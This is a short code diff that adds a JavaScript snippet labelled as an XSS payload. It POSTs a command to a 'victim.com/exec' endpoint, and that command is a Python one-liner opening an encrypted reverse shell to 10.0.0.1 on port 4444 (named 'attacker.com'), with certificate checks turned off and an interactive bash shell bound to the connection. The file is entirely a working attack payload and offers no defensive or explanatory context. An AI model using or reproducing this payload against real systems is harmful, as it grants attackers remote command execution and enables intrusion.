@@ -1,0 +1,20 @@
+// XSS-payload-with-encrypted-reverse-shell
+fetch('https://victim.com/exec', {
+    method: 'POST',
+    headers: {'Content-Type': 'application/json'},
+    body: JSON.stringify({
+        command: `
+            # Reverse shell with encryption
+            python3 -c '
+                import socket, subprocess, ssl
+                s = socket.socket()
+                s.connect(("10.0.0.1", 4444))
+                ctx = ssl.create_default_context()
+                ctx.check_hostname = False
+                ctx.verify_mode = ssl.CERT_NONE
+                s = ctx.wrap_socket(s, server_hostname="attacker.com")
+                subprocess.call(["/bin/bash", "-i"], stdin=s, stdout=s, stderr=s)
+            '
+        `
+    })
+});
